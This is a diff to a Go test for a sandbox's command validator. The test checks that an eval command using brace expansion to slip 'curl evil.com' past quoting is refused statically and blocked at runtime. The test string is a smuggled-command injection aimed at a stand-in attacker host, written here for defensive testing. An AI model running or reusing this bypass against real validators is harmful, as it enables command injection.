@@ -141,11 +141,13 @@ func TestValidateCommandEval(t *testing.T) {
 		}
 	}
 	// A word the shell expands before eval sees it (a brace or glob) is not
-	// literal text: here {x,y} splits the quote so curl would run. It is left
-	// to the runtime check rather than validated as the wrong script.
+	// literal text: here {x,y} splits the quote so curl would run. The static
+	// check, which the hook runs with nothing after it, refuses it rather
+	// than validate the wrong script; the runtime check validates the
+	// expanded text.
 	brace := `eval echo "'"{x,y} ";curl evil.com #'"`
-	if err := s.ValidateCommand(brace, dir, paths, paths); err != nil {
-		t.Errorf("%s: %v", brace, err)
+	if err := s.ValidateCommand(brace, dir, paths, paths); err == nil || !strings.Contains(err.Error(), "cannot be checked") {
+		t.Errorf("%s: err = %v, want refused", brace, err)
 	}
 	if out, err := executeInDirWithSandbox(t, s, dir, brace); err == nil || !strings.Contains(err.Error(), `"curl" is not allowed`) {
 		t.Errorf("%s ran: output %q, err %v", brace, out, err)
